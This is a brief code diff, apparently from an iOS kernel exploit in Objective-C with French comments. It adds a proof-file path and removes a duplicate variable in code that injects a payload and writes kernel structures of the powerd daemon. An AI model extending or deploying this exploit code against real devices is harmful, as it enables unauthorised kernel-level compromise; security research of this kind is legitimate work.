@@ -2110,6 +2110,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
             NSString *scriptPath = [docDir
                 stringByAppendingPathComponent:@"x.sh"];
+            NSString *proofPath = [docDir stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
                 [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
             if (inject) {
@@ -2403,7 +2404,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // (mesure du 31/12 06:10:53).
                     int wAct = wF2B(actAddr, payloadAddr);
                     b1bOps += 2;
-                    uint64_t w548 = 0;
                     // v205 : p_sigmask et p_sigignore valent 0 chez powerd
                     // (mesure v166/v168) ; on ne les ecrit plus.
                     uint64_t w548 = 0;
